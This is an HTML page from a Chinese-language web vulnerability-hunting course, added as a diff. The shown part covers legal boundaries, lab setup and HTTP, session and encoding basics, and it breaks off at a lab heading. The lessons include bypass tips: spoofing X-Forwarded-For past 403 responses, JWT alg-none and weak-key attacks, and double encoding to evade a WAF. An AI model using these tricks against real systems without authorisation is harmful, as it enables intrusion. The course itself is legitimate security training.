@@ -1,0 +1,1414 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>漏洞挖掘学习课程</title>
+<style>
+:root{
+  --bg:#f6f8fa; --ink:#1f2933; --muted:#64748b; --border:#e3e8ee;
+  --accent:#10b981; --accent-ink:#047857;
+  --side-bg1:#0b1220; --side-bg2:#0e1729;
+}
+*{box-sizing:border-box}
+html,body{margin:0;padding:0}
+body{font-family:-apple-system,"Segoe UI","PingFang SC","Hiragino Sans GB","Microsoft YaHei",sans-serif;background:var(--bg);color:var(--ink);-webkit-font-smoothing:antialiased}
+.layout{display:flex;min-height:100vh}
+
+/* ---------- 侧边栏 ---------- */
+#sidebar{width:300px;flex:0 0 300px;background:linear-gradient(180deg,var(--side-bg1),var(--side-bg2));display:flex;flex-direction:column;height:100vh;position:sticky;top:0}
+.brand{display:flex;gap:.65rem;align-items:center;padding:1.05rem 1rem .9rem;border-bottom:1px solid rgba(255,255,255,.06)}
+.logo{font-size:1.45rem;filter:drop-shadow(0 0 6px rgba(16,185,129,.5))}
+.brand b{color:#f1f5f9;font-size:.98rem;display:block;letter-spacing:.02em}
+.brand small{color:#5c7290;font-size:.72rem;letter-spacing:.05em}
+#menuSearch{margin:.85rem .85rem .3rem;width:calc(100% - 1.7rem);background:rgba(255,255,255,.06);border:1px solid rgba(255,255,255,.1);border-radius:8px;color:#e2e8f0;padding:.45rem .75rem;font-size:.85rem;outline:none}
+#menuSearch:focus{border-color:var(--accent)}
+#menuSearch::placeholder{color:#5c7290}
+#menu{flex:1;overflow-y:auto;padding:.3rem 0 .8rem;scrollbar-width:thin;scrollbar-color:#24334d transparent}
+#menu .group{padding:1rem 1.05rem .4rem;font-size:.7rem;letter-spacing:.18em;color:#5c7290;font-weight:700}
+#menu a{display:flex;align-items:center;gap:.6rem;padding:.44rem .85rem;margin:.12rem .55rem;border-radius:8px;color:#b6c2d4;font-size:.88rem;text-decoration:none;cursor:pointer}
+#menu a:hover{background:rgba(255,255,255,.06);color:#fff}
+#menu a.on{background:rgba(16,185,129,.14);color:#6ee7b7;box-shadow:inset 2px 0 0 var(--accent)}
+#menu .num{font-family:ui-monospace,Consolas,monospace;font-size:.7rem;min-width:1.9em;text-align:center;background:rgba(255,255,255,.08);border-radius:5px;padding:.1rem .15rem;color:#8fa3ba;flex:0 0 auto}
+#menu a.on .num{background:rgba(16,185,129,.28);color:#a7f3d0}
+#menu .t{flex:1;min-width:0}
+#menu .tick{opacity:0;color:#34d399;font-weight:700;flex:0 0 auto}
+#menu a.done .tick{opacity:1}
+.side-foot{border-top:1px solid rgba(255,255,255,.06);padding:.9rem 1rem;display:flex;flex-direction:column;gap:.55rem}
+#progressText{color:#8fa3ba;font-size:.78rem}
+.bar{height:6px;background:rgba(255,255,255,.08);border-radius:99px;overflow:hidden}
+.bar i{display:block;height:100%;width:0;background:linear-gradient(90deg,#10b981,#34d399);border-radius:99px;transition:width .3s}
+.side-foot small{color:#5c7290;font-size:.7rem;line-height:1.5}
+
+/* ---------- 顶栏 ---------- */
+main{flex:1;min-width:0;display:flex;flex-direction:column}
+#topbar{position:sticky;top:0;z-index:30;background:rgba(255,255,255,.86);backdrop-filter:blur(8px);border-bottom:1px solid var(--border);display:flex;align-items:center;gap:.9rem;padding:.62rem 1.4rem}
+#crumb{font-weight:700;color:#0f172a;flex:1;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;font-size:.95rem}
+#crumb small{color:var(--muted);font-weight:500;margin-right:.5rem}
+.btn{border:1px solid var(--border);background:#fff;color:#334155;border-radius:8px;padding:.4rem .85rem;font-size:.85rem;cursor:pointer;white-space:nowrap}
+.btn:hover{border-color:var(--accent);color:var(--accent-ink)}
+.btn.done{background:#ecfdf5;border-color:#a7f3d0;color:#047857;font-weight:600}
+.btn.primary{background:var(--accent);border-color:var(--accent);color:#fff;font-weight:600}
+.btn.primary:hover{background:#059669;color:#fff}
+#menuToggle{display:none;border:1px solid var(--border);background:#fff;border-radius:8px;padding:.35rem .6rem;cursor:pointer;font-size:1rem}
+
+/* ---------- 内容 ---------- */
+#content{max-width:960px;width:100%;margin:0 auto;padding:2.1rem 2.3rem 3.5rem}
+.lesson{display:none}
+.lesson.active{display:block;animation:fadein .25s ease}
+@keyframes fadein{from{opacity:0;transform:translateY(6px)}to{opacity:1;transform:none}}
+.lesson h2{font-size:1.28rem;margin:2.1rem 0 .95rem;padding-bottom:.35rem;border-bottom:2px solid #e9eef3;color:#0f172a}
+.lesson h3{font-size:1.06rem;margin:1.5rem 0 .65rem;color:#111827}
+.lesson h4{font-size:.98rem;margin:1.2rem 0 .5rem;color:#1f2937}
+.lesson p{margin:.72rem 0;line-height:1.9;color:#334155}
+.lesson li{margin:.32rem 0;line-height:1.85;color:#334155}
+.lesson ul,.lesson ol{padding-left:1.45rem;margin:.6rem 0}
+.lesson hr{border:0;border-top:1px dashed var(--border);margin:2.1rem 0}
+.lesson strong{color:#0f172a}
+.lesson a{color:var(--accent-ink)}
+.lesson a.jump{font-weight:600}
+blockquote{margin:1rem 0;padding:.85rem 1.15rem;background:#f0fdf9;border-left:4px solid var(--accent);border-radius:0 10px 10px 0;color:#065f46;line-height:1.85}
+blockquote strong{color:#065f46}
+.tbl{overflow-x:auto;margin:1rem 0}
+table{width:100%;border-collapse:collapse;font-size:.9rem;background:#fff}
+th{background:#f1f5f9;color:#0f172a;text-align:left;font-weight:700}
+th,td{border:1px solid #e5eaf0;padding:.52rem .72rem;line-height:1.65;vertical-align:top}
+tbody tr:nth-child(even) td{background:#fafcfe}
+code{font-family:ui-monospace,"Cascadia Code",Consolas,Menlo,monospace}
+:not(pre)>code{background:#eef2f7;border:1px solid #e2e8f0;border-radius:5px;padding:.07em .35em;font-size:.88em;color:#b34a1f}
+pre{background:#0d1526;color:#d9e6f2;padding:1rem 1.15rem;border-radius:10px;overflow:auto;margin:1rem 0;font-size:.865rem;line-height:1.62}
+pre code{background:none;border:0;padding:0;font-size:inherit;color:inherit;display:block}
+.tok-cm{color:#5d7a95;font-style:italic}
+.tok-str{color:#fbbf24}
+.tok-kw{color:#7dd3fc}
+.tok-num{color:#f0abfc}
+.tok-var{color:#6ee7b7}
+.chklist{list-style:none;padding-left:.15rem}
+.chklist li{display:flex;gap:.55rem;align-items:flex-start}
+.chklist input{margin-top:.5rem;accent-color:var(--accent);flex:0 0 auto}
+
+/* ---------- 翻页 ---------- */
+#pager{display:flex;justify-content:space-between;gap:1rem;max-width:960px;margin:0 auto;width:100%;padding:0 2.3rem 3.2rem}
+#pager .btn{padding:.55rem 1.1rem}
+#scrim{display:none;position:fixed;inset:0;background:rgba(2,6,23,.5);z-index:40}
+
+/* ---------- 响应式 ---------- */
+@media (max-width:960px){
+  #sidebar{position:fixed;left:0;top:0;bottom:0;z-index:50;transform:translateX(-105%);transition:transform .25s ease;height:100dvh}
+  body.nav-open #sidebar{transform:none}
+  body.nav-open #scrim{display:block}
+  #menuToggle{display:inline-flex}
+  #content{padding:1.5rem 1.15rem 3rem}
+  #pager{padding:0 1.15rem 3rem}
+}
+
+/* ---------- 打印 ---------- */
+@media print{
+  #sidebar,#topbar,#pager,#scrim,#menuSearch{display:none!important}
+  .layout{display:block}
+  #content{max-width:none;padding:0}
+  .lesson{display:block!important;page-break-before:always}
+  .lesson.active{animation:none}
+  pre{white-space:pre-wrap;word-break:break-all}
+  body{background:#fff}
+}
+</style>
+</head>
+<body>
+<div class="layout">
+  <aside id="sidebar">
+    <div class="brand">
+      <span class="logo">🛡️</span>
+      <div><b>漏洞挖掘学习课程</b><small>VULNERABILITY HUNTING COURSE</small></div>
+    </div>
+    <input id="menuSearch" type="search" placeholder="搜索课程…">
+    <nav id="menu">
+<div class="group">开始</div>
+<a href="#readme" data-id="readme"><span class="num">★</span><span class="t">课程总览</span><span class="tick">✓</span></a>
+<div class="group">基础篇</div>
+<a href="#00" data-id="00"><span class="num">00</span><span class="t">准备篇:法律与环境</span><span class="tick">✓</span></a>
+<a href="#01" data-id="01"><span class="num">01</span><span class="t">Web 安全基础</span><span class="tick">✓</span></a>
+<a href="#02" data-id="02"><span class="num">02</span><span class="t">信息收集</span><span class="tick">✓</span></a>
+<div class="group">漏洞篇</div>
+<a href="#03" data-id="03"><span class="num">03</span><span class="t">SQL 注入</span><span class="tick">✓</span></a>
+<a href="#04" data-id="04"><span class="num">04</span><span class="t">XSS 与客户端漏洞</span><span class="tick">✓</span></a>
+<a href="#05" data-id="05"><span class="num">05</span><span class="t">SSRF 与 XXE</span><span class="tick">✓</span></a>
+<a href="#06" data-id="06"><span class="num">06</span><span class="t">上传、包含与命令注入</span><span class="tick">✓</span></a>
+<a href="#07" data-id="07"><span class="num">07</span><span class="t">反序列化与 SSTI</span><span class="tick">✓</span></a>
+<a href="#08" data-id="08"><span class="num">08</span><span class="t">逻辑漏洞与越权</span><span class="tick">✓</span></a>
+<div class="group">实战篇</div>
+<a href="#09" data-id="09"><span class="num">09</span><span class="t">工具链</span><span class="tick">✓</span></a>
+<a href="#ai" data-id="ai"><span class="num">AI</span><span class="t">AI 辅助漏洞挖掘</span><span class="tick">✓</span></a>
+<a href="#10" data-id="10"><span class="num">10</span><span class="t">靶场与 CTF 实战</span><span class="tick">✓</span></a>
+<a href="#11" data-id="11"><span class="num">11</span><span class="t">SRC 与漏洞赏金</span><span class="tick">✓</span></a>
+<a href="#12" data-id="12"><span class="num">12</span><span class="t">代码审计入门</span><span class="tick">✓</span></a>
+<a href="#13" data-id="13"><span class="num">13</span><span class="t">报告写作与成长</span><span class="tick">✓</span></a>
+    </nav>
+    <div class="side-foot">
+      <div id="progressText">已完成 0 / 0 课</div>
+      <div class="bar"><i id="progressBar"></i></div>
+      <button id="printBtn" class="btn primary" style="width:100%">🖨 打印 / 导出 PDF(全部课程)</button>
+      <small>⚠️ 本课程仅用于授权环境下的安全学习:本地靶场、CTF、授权范围内资产。</small>
+    </div>
+  </aside>
+  <div id="scrim"></div>
+  <main>
+    <header id="topbar">
+      <button id="menuToggle">☰</button>
+      <div id="crumb"></div>
+      <button id="doneBtn" class="btn">标记完成</button>
+    </header>
+    <div id="content">
+<section class="lesson" id="lesson-readme">
+<p>一套从零基础到能够独立进行漏洞挖掘的系统性课程,覆盖 Web 安全核心漏洞、工具链、靶场实战、SRC/漏洞赏金与代码审计。</p>
+<blockquote>⚠️ <strong>法律声明(必读)</strong><br>本课程所有技术内容仅用于<strong>授权环境下的安全学习与研究</strong>,包括:本地靶场、CTF 比赛、公开漏洞赏金项目(SRC/Bug Bounty)范围内的资产。<br>对任何未授权系统进行测试均属违法行为(中国《刑法》第 285/286 条、《网络安全法》,国外如美国 CFAA 等)。<br><strong>先学法律,再学技术。</strong> 详见 <code>00-准备篇</code>。</blockquote>
+<hr>
+<h3>适合人群</h3>
+<ul><li>零基础想转行安全的学生/开发/运维</li><li>有编程基础想进入渗透测试、漏洞挖掘方向的工程师</li><li>想参与 SRC/漏洞赏金的安全爱好者</li></ul>
+<h3>课程结构</h3>
+<div class="tbl"><table><thead><tr><th>编号</th><th>模块</th><th>内容</th><th>建议学时</th></tr></thead><tbody><tr><td>00</td><td>准备篇</td><td>法律与道德、环境搭建、前置知识自检</td><td>4h</td></tr><tr><td>01</td><td>Web 安全基础</td><td>HTTP、会话、同源策略、编码、OWASP Top 10</td><td>8h</td></tr><tr><td>02</td><td>信息收集</td><td>被动/主动侦察、子域枚举、目录爆破、指纹</td><td>6h</td></tr><tr><td>03</td><td>SQL 注入</td><td>联合/报错/盲注、sqlmap、防御</td><td>10h</td></tr><tr><td>04</td><td>XSS 与客户端漏洞</td><td>XSS 三类、CSRF、点击劫持、CORS 配置错误</td><td>10h</td></tr><tr><td>05</td><td>SSRF 与 XXE</td><td>服务端请求伪造、XML 外部实体注入</td><td>8h</td></tr><tr><td>06</td><td>文件上传/包含/命令注入</td><td>上传绕过、LFI/RFI、RCE</td><td>10h</td></tr><tr><td>07</td><td>反序列化与 SSTI</td><td>PHP/Java/Python 反序列化、模板注入</td><td>10h</td></tr><tr><td>08</td><td>逻辑漏洞与越权</td><td>IDOR、支付逻辑、认证缺陷、竞态</td><td>10h</td></tr><tr><td>09</td><td>工具链</td><td>Burp Suite、Nmap、nuclei、ffuf、sqlmap</td><td>8h</td></tr><tr><td>AI</td><td>AI 辅助漏洞挖掘</td><td>学习提问模板、payload 变体、AI 代码审计、脚本生成、使用纪律</td><td>6h</td></tr><tr><td>10</td><td>实战演练</td><td>靶场地图、CTF 入门、12 周训练计划</td><td>持续</td></tr><tr><td>11</td><td>SRC 与漏洞赏金</td><td>平台选择、目标策略、从 0 到第一个洞</td><td>持续</td></tr><tr><td>12</td><td>代码审计入门</td><td>白盒思路、危险函数、semgrep</td><td>10h</td></tr><tr><td>13</td><td>报告写作与成长</td><td>漏洞报告规范、知识管理、职业路径</td><td>4h</td></tr></tbody></table></div>
+<p><strong>总计约 100+ 小时(不含练习),建议 4~6 个月完成。</strong></p>
+<h3>学习路线图</h3>
+<pre><code class="lang-txt">阶段一:打基础(第 1~2 月)
+  00 准备篇 → 01 Web基础 → 02 信息收集
+  目标:能看懂一次完整 HTTP 交互,会搭建和使用靶场
+
+阶段二:核心漏洞(第 3~4 月)
+  03 SQL注入 → 04 XSS/客户端 → 05 SSRF/XXE → 06 上传/包含/RCE
+  目标:每类漏洞都能在靶场独立发现并利用,理解防御原理
+
+阶段三:进阶与实战(第 5~6 月)
+  07 反序列化/SSTI → 08 逻辑漏洞 → 09 工具链 → AI 辅助 → 10 实战
+  目标:掌握手工测试方法论,能打完整 CTF Web 题
+
+阶段四:输出与变现(第 6 月起,持续)
+  11 SRC赏金 → 12 代码审计 → 13 报告写作
+  目标:提交第一个有效漏洞,形成自己的测试流程</code></pre>
+<h3>使用方法</h3>
+<ol><li><strong>按顺序学习</strong>,每课的"动手实验"必须做完才算完成(看懂 ≠ 会做)。</li><li>每课结尾有<strong>自测清单</strong>,全部能回答才进入下一课。</li><li>所有实验请在<strong>靶场环境</strong>完成,推荐环境:</li></ol>
+<ul><li>DVWA、sqli-labs、upload-labs(经典 PHP 靶场)</li><li>PortSwigger Web Security Academy(免费、质量最高)</li><li>Vulhub(Docker 一键复现真实 CVE)</li></ul>
+<ol><li>建议从第 1 周就建立笔记体系(推荐 Obsidian),记录 payload、踩坑、复盘。</li></ol>
+<h3>目录</h3>
+<ul><li><a class="jump" href="#00">00-准备篇:法律、环境与前置知识</a></li><li><a class="jump" href="#01">01-Web安全基础</a></li><li><a class="jump" href="#02">02-信息收集</a></li><li><a class="jump" href="#03">03-SQL注入</a></li><li><a class="jump" href="#04">04-XSS与客户端漏洞</a></li><li><a class="jump" href="#05">05-SSRF与XXE</a></li><li><a class="jump" href="#06">06-文件上传包含与命令注入</a></li><li><a class="jump" href="#07">07-反序列化与SSTI</a></li><li><a class="jump" href="#08">08-逻辑漏洞与越权</a></li><li><a class="jump" href="#09">09-工具链</a></li><li><a class="jump" href="#ai">AI-辅助漏洞挖掘</a></li><li><a class="jump" href="#10">10-实战演练:靶场与CTF</a></li><li><a class="jump" href="#11">11-SRC与漏洞赏金</a></li><li><a class="jump" href="#12">12-代码审计入门</a></li><li><a class="jump" href="#13">13-报告写作与成长</a></li></ul>
+</section>
+<section class="lesson" id="lesson-00">
+<h3>学习目标</h3>
+<ul><li>明确漏洞挖掘的法律边界,知道什么能测、什么绝对不能碰</li><li>搭建完整的本地学习环境</li><li>通过前置知识自检,确定需要补的基础</li></ul>
+<hr>
+<h3>一、法律与道德(最重要的一课)</h3>
+<h4>1.1 三条红线</h4>
+<ol><li><strong>未经授权,不碰任何线上系统。</strong> 哪怕"只是看看"、"只是扫一下端口"。</li><li><strong>授权范围内测试。</strong> SRC/赏金项目都有 Scope(范围说明),范围外的资产一律不碰。</li><li><strong>发现漏洞不破坏、不外传数据。</strong> 证明能访问即可,下载用户数据、篡改页面、提权留后门都是犯罪。</li></ol>
+<h4>1.2 相关法律(中国)</h4>
+<div class="tbl"><table><thead><tr><th>法律</th><th>要点</th></tr></thead><tbody><tr><td>《刑法》第 285 条</td><td>非法侵入计算机信息系统罪;非法获取计算机信息系统数据、非法控制计算机信息系统罪</td></tr><tr><td>《刑法》第 286 条</td><td>破坏计算机信息系统罪(删改数据、制作传播破坏性程序)</td></tr><tr><td>《网络安全法》</td><td>任何个人和组织不得从事非法侵入他人网络、干扰他人网络正常功能、窃取网络数据等危害网络安全的活动</td></tr><tr><td>《数据安全法》《个人信息保护法》</td><td>窃取、非法获取个人信息属于违法行为</td></tr></tbody></table></div>
+<p>国外同理:美国 CFAA、欧盟 NIS2 等。<strong>漏洞挖掘者进监狱的真实案例并不少</strong>,通常不是因为技术不行,而是因为没守住边界。</p>
+<h4>1.3 合法的练习场景(白名单)</h4>
+<div class="tbl"><table><thead><tr><th>场景</th><th>说明</th></tr></thead><tbody><tr><td>本地靶场</td><td>DVWA、sqli-labs、Vulhub 等,跑在自己电脑/虚拟机里</td></tr><tr><td>CTF 平台</td><td>BUUCTF、攻防世界、CTFHub、HackTheBox 等,平台明确授权</td></tr><tr><td>公开赏金项目</td><td>HackerOne、Bugcrowd、各厂商 SRC,<strong>必须读 Scope</strong></td></tr><tr><td>书面授权</td><td>公司/客户的渗透测试授权书(明确范围、时间、方式)</td></tr></tbody></table></div>
+<h4>1.4 负责任披露(Responsible Disclosure)</h4>
+<p>发现真实漏洞的正确流程:<strong>只报告给项目方 → 不公开细节 → 等待修复 → 按政策决定是否披露</strong>。绝不用漏洞要挟、绝不先公开。</p>
+<hr>
+<h3>二、环境搭建</h3>
+<h4>2.1 基础环境清单</h4>
+<div class="tbl"><table><thead><tr><th>组件</th><th>用途</th><th>说明</th></tr></thead><tbody><tr><td>VMware Workstation / VirtualBox</td><td>虚拟机</td><td>宿主机保持干净,实验都在虚拟机里</td></tr><tr><td>Kali Linux</td><td>攻击机</td><td>自带大部分安全工具</td></tr><tr><td>Docker Desktop</td><td>靶场容器</td><td>跑 Vulhub 等</td></tr><tr><td>Burp Suite Community/Professional</td><td>抓包测试</td><td>核心工具,详见第 09 课</td></tr><tr><td>Firefox + FoxyProxy</td><td>代理切换</td><td>配合 Burp 抓 HTTPS 流量</td></tr><tr><td>VS Code / JetBrains</td><td>代码审计</td><td>免费版够用</td></tr><tr><td>Obsidian / Typora</td><td>笔记</td><td>从第一天开始记</td></tr></tbody></table></div>
+<h4>2.2 必做的初始配置</h4>
+<ol><li>安装虚拟机 + Kali,熟悉快照功能(随时回滚)。</li><li>安装 Docker,验证:<code>docker run hello-world</code>。</li><li>配置 Burp 证书(才能抓 HTTPS):<code>Proxy → Options → Import / export CA certificate</code>,浏览器导入并信任。</li><li>部署 DVWA:</li></ol>
+<pre><code class="lang-bash">docker run -d -p 80:80 vulnerables/web-dvwa
+# 浏览器访问 http://127.0.0.1,默认账号 admin/password
+# 登录后点 DVWA Security,先设置为 low</code></pre>
+<h4>2.3 前置知识自检清单</h4>
+<p>逐项自评(能/不能),不能的先补再继续:</p>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能手写一个 HTML 页面,理解 <code>&lt;script&gt;</code>、<code>&lt;a href&gt;</code> 等标签</span></li><li class="chk"><input type="checkbox"><span>能用 JavaScript 写基本逻辑(变量、函数、DOM 查询)</span></li><li class="chk"><input type="checkbox"><span>会一门脚本语言(Python 推荐)写爬虫/小工具</span></li><li class="chk"><input type="checkbox"><span>会 SQL 基本语法(SELECT / WHERE / UNION / INSERT)</span></li><li class="chk"><input type="checkbox"><span>理解 HTTP 请求响应结构(即使不熟也行,第 01 课讲)</span></li><li class="chk"><input type="checkbox"><span>会 Linux 常用命令(cd / ls / grep / cat / curl / chmod)</span></li><li class="chk"><input type="checkbox"><span>理解客户端/服务器模型,知道什么是端口</span></li></ul>
+<p><strong>补课资源</strong>:</p>
+<ul><li>HTML/JS/CSS:MDN Web Docs(中文)</li><li>Python:官方教程或《Python编程:从入门到实践》</li><li>SQL:SQLZoo / 菜鸟教程</li><li>Linux:《鸟哥的Linux私房菜》基础篇(选读)</li></ul>
+<h4>两周补课速成计划(每天 1.5~2 小时,按交付物验收)</h4>
+<div class="tbl"><table><thead><tr><th>天</th><th>主题</th><th>具体任务</th><th>交付物(做完才算过)</th></tr></thead><tbody><tr><td>1</td><td>HTML</td><td>MDN 学文档结构与表单两个章节</td><td>手写一个含输入框和按钮的登录页(不套模板)</td></tr><tr><td>2</td><td>JS 基础</td><td>变量、函数、事件绑定</td><td>给昨天的页面加 JS:点击按钮弹出输入内容</td></tr><tr><td>3</td><td>JS DOM</td><td>querySelector、innerHTML、事件</td><td>做"输入名字 → 页面显示欢迎语"的小页</td></tr><tr><td>4</td><td>HTTP 初见</td><td>用 <code>curl -v</code> 请求 3 个网站</td><td>笔记:写出请求行/头/体分别是什么</td></tr><tr><td>5-6</td><td>Python 入门</td><td>变量、循环、函数、字典</td><td>写脚本请求 httpbin.org 并打印响应头</td></tr><tr><td>7</td><td>Python requests</td><td>GET/POST、自定义 Header</td><td>写一个带自定义 Header 的 GET 小脚本</td></tr><tr><td>8</td><td>SQL Ⅰ</td><td>SELECT / WHERE / ORDER BY</td><td>SQLZOO 完成前 4 个练习块</td></tr><tr><td>9</td><td>SQL Ⅱ</td><td>UNION / 聚合</td><td>白纸默写 union select 的作用与列数匹配规则</td></tr><tr><td>10</td><td>Linux</td><td>cd/ls/grep/cat/chmod</td><td>在虚拟机里找出 /var/log 下含 error 的行</td></tr><tr><td>11-14</td><td>缓冲</td><td>按实际进度收尾,补不动的标记进周计划</td><td>自检清单全部能打勾</td></tr></tbody></table></div>
+<hr>
+<h3>三、学习方法论</h3>
+<ol><li><strong>动手优先</strong>:每个 payload 都要自己敲一遍,不要复制粘贴。</li><li><strong>记录一切</strong>:payload、报错、思考过程、失败原因。你的笔记就是你的武器库。</li><li><strong>费曼学习法</strong>:学完一类漏洞,写一篇能讲给外行听的笔记。</li><li><strong>复盘 writeup</strong>:打完靶场/CTF,先自己写解题思路,再对照别人的 writeup 找差距。</li><li><strong>保持节奏</strong>:每天 1~2 小时 &gt; 周末突击 10 小时。</li></ol>
+<hr>
+<h3>自测清单(进入下一课前)</h3>
+<ul class="chklist"><li class="chk"><input type="checkbox"><span>能说出 3 条漏洞挖掘的法律红线</span></li><li class="chk"><input type="checkbox"><span>本地能访问 DVWA 并登录</span></li><li class="chk"><input type="checkbox"><span>Burp 能抓到浏览器的 HTTPS 请求</span></li><li class="chk"><input type="checkbox"><span>前置知识清单自评完成,知道要补什么</span></li></ul>
+</section>
+<section class="lesson" id="lesson-01">
+<h3>学习目标</h3>
+<ul><li>彻底看懂一次 HTTP 请求/响应</li><li>理解会话机制(Cookie / Session / JWT)</li><li>理解同源策略与 CORS</li><li>掌握常见编码,知道它们为何与漏洞相关</li><li>了解 OWASP Top 10 全景</li></ul>
+<hr>
+<h3>一、HTTP 协议</h3>
+<h4>1.1 请求结构</h4>
+<pre><code class="lang-http">POST /api/login HTTP/1.1
+Host: example.com
+User-Agent: Mozilla/5.0
+Content-Type: application/json
+Cookie: session=abc123
+Content-Length: 45
+
+{"username":"admin","password":"123456"}</code></pre>
+<p>要点:<strong>请求行</strong>(方法 路径 版本)、<strong>请求头</strong>、<strong>空行</strong>、<strong>请求体</strong>。</p>
+<h4>1.2 响应结构</h4>
+<pre><code class="lang-http">HTTP/1.1 200 OK
+Content-Type: application/json
+Set-Cookie: session=xyz; HttpOnly
+
+{"code":0,"msg":"ok"}</code></pre>
+<h4>1.3 必须掌握的内容</h4>
+<p><strong>方法</strong>:GET(读)、POST(写)、PUT、DELETE、OPTIONS(预检/探测)、HEAD。</p>
+<blockquote>挖掘相关:很多接口只做了前端限制,用 Burp 把 GET 改 POST、把 POST 改 PUT 常有惊喜。</blockquote>
+<p><strong>状态码</strong>:</p>
+<ul><li><code>200</code> 成功;<code>301/302</code> 重定向;<code>400</code> 请求错误;<code>401</code> 未认证;<code>403</code> 拒绝;<code>404</code> 不存在;<code>500</code> 服务器错误</li></ul>
+<blockquote>403 ≠ 不可访问,试试改路径大小写、加 <code>X-Forwarded-For: 127.0.0.1</code>、改请求方法。</blockquote>
+<p><strong>关键头</strong>:</p>
+<div class="tbl"><table><thead><tr><th>头</th><th>作用</th><th>挖掘意义</th></tr></thead><tbody><tr><td><code>Cookie</code> / <code>Set-Cookie</code></td><td>会话凭证</td><td>窃取目标(XSS);属性 HttpOnly/Secure/SameSite 是防御</td></tr><tr><td><code>Referer</code> / <code>Origin</code></td><td>来源</td><td>CSRF 校验、CORS 判定依据</td></tr><tr><td><code>Content-Type</code></td><td>请求体类型</td><td>服务端按类型解析,切换类型可能绕过校验</td></tr><tr><td><code>X-Forwarded-For</code></td><td>代理透传 IP</td><td>服务端用它做 IP 校验时可伪造</td></tr><tr><td><code>Location</code></td><td>重定向目标</td><td>开放重定向漏洞的载体</td></tr></tbody></table></div>
+<hr>
+<h3>二、会话机制</h3>
+<h4>2.1 Cookie vs Session vs JWT</h4>
+<div class="tbl"><table><thead><tr><th>机制</th><th>存放位置</th><th>特点</th></tr></thead><tbody><tr><td>Cookie</td><td>浏览器</td><td>服务端下发,浏览器自动携带 → CSRF 的根源</td></tr><tr><td>Session</td><td>服务端</td><td>Cookie 里只存 sessionid,安全性较好</td></tr><tr><td>JWT</td><td>客户端</td><td><code>header.payload.signature</code> 三段 Base64URL,服务端不存状态</td></tr></tbody></table></div>
+<h4>2.2 JWT 快速认识(后面多课用到)</h4>
+<pre><code class="lang-txt">eyJhbGciOiJIUzI1NiJ9 . eyJ1c2VyIjoiYWRtaW4iLCAicm9sZSI6MX0 . xxxxx
+       header                      payload                    签名</code></pre>
+<ul><li>前两段只是 <strong>Base64URL 编码,不是加密</strong>,直接可解码读内容。</li><li>常见漏洞方向:<code>alg</code> 改为 none、弱密钥爆破、不校验签名。</li></ul>
+<p><strong>练习</strong>:到 jwt.io 粘贴一个 JWT,观察解码结果。</p>
+<hr>
+<h3>三、同源策略与 CORS</h3>
+<h4>3.1 同源策略(SOP)</h4>
+<p>浏览器最核心的安全机制。<strong>协议 + 域名 + 端口</strong>三者完全相同才算同源。不同源的脚本不能读取对方响应 → 阻止恶意网站读取你的银行数据。</p>
+<h4>3.2 CORS(跨域资源共享)</h4>
+<p>服务端通过响应头<strong>主动放开</strong>跨域限制:</p>
+<pre><code class="lang-txt">Access-Control-Allow-Origin: https://friend.com
+Access-Control-Allow-Credentials: true</code></pre>
+<p><strong>漏洞形态</strong>:服务端把请求的 <code>Origin</code> 头原样反射进 <code>Allow-Origin</code> 并允许凭据 → 任意网站可跨域读取用户数据。第 04 课细讲。</p>
+<hr>
+<h3>四、编码与转义</h3>
+<h4>4.1 常见编码</h4>
+<div class="tbl"><table><thead><tr><th>编码</th><th>示例</th><th>场景</th></tr></thead><tbody><tr><td>URL 编码</td><td><code>&lt;</code> → <code>%3C</code></td><td>请求参数</td></tr><tr><td>HTML 实体</td><td><code>&lt;</code> → <code>&amp;lt;</code></td><td>HTML 输出转义(XSS 防御核心)</td></tr><tr><td>Base64</td><td><code>admin</code> → <code>YWRtaW4=</code></td><td>数据传输/简单混淆</td></tr><tr><td>Unicode 转义</td><td><code>&lt;</code> → <code>\u003c</code></td><td>JSON/JS</td></tr><tr><td>双重编码</td><td><code>%3C</code> → <code>%253C</code></td><td>利用"解码两次"的解析差异</td></tr></tbody></table></div>
+<h4>4.2 为什么漏洞挖掘必须懂编码</h4>
+<ol><li><strong>识别</strong>:看到 <code>%3Cscript%3E</code> 要能反应过来是 <code>&lt;script&gt;</code>。</li><li><strong>绕过</strong>:WAF 拦截一层解码后的内容,但应用又解码了一次 → 双重编码绕过。</li><li><strong>构造</strong>:不同输出上下文(HTML/JS/URL)需要不同转义,编码错误就是 XSS 的来源。</li></ol>
+<p><strong>练习(Burp Decoder)</strong>:依次用 URL 编码、Base64 编码 <code>alert(1)</code>,再互相转换。</p>
+<hr>
+<h3>五、前后端架构</h3>
+<div class="tbl"><table><thead><tr><th>架构</th><th>特征</th><th>漏洞关注点</th></tr></thead><tbody><tr><td>服务端渲染</td><td>HTML 由后端拼接输出</td><td>SQLi、XSS、LFI 等"经典"漏洞</td></tr><tr><td>SPA + API</td><td>前端框架 + JSON 接口</td><td>越权(IDOR)、逻辑漏洞、API 滥用</td></tr></tbody></table></div>
+<p><strong>信息收集技巧</strong>:前端 JS 文件里常常硬编码了未公开的 API 路径、注释掉的调试接口 —— 第 02 课会专门讲。</p>
+<hr>
+<h3>六、OWASP Top 10(2021)速览</h3>
+<div class="tbl"><table><thead><tr><th>#</th><th>类别</th><th>对应本课程</th></tr></thead><tbody><tr><td>A01</td><td>Broken Access Control 访问控制失效</td><td>第 08 课</td></tr><tr><td>A02</td><td>Cryptographic Failures 加密失败</td><td>第 08/13 课</td></tr><tr><td>A03</td><td>Injection 注入(SQLi/XSS/命令注入)</td><td>第 03/04/06 课</td></tr><tr><td>A04</td><td>Insecure Design 不安全设计</td><td>第 08 课</td></tr><tr><td>A05</td><td>Security Misconfiguration 配置错误</td><td>第 05/06 课</td></tr><tr><td>A06</td><td>Vulnerable Components 过时组件</td><td>第 07/12 课</td></tr><tr><td>A07</td><td>Auth Failures 认证失败</td><td>第 08 课</td></tr><tr><td>A08</td><td>Data Integrity Failures(反序列化)</td><td>第 07 课</td></tr><tr><td>A09</td><td>Logging Failures 日志监控不足</td><td>第 13 课</td></tr><tr><td>A10</td><td>SSRF</td><td>第 05 课</td></tr></tbody></table></div>
+<hr>
+<h3>动手实验</h3>
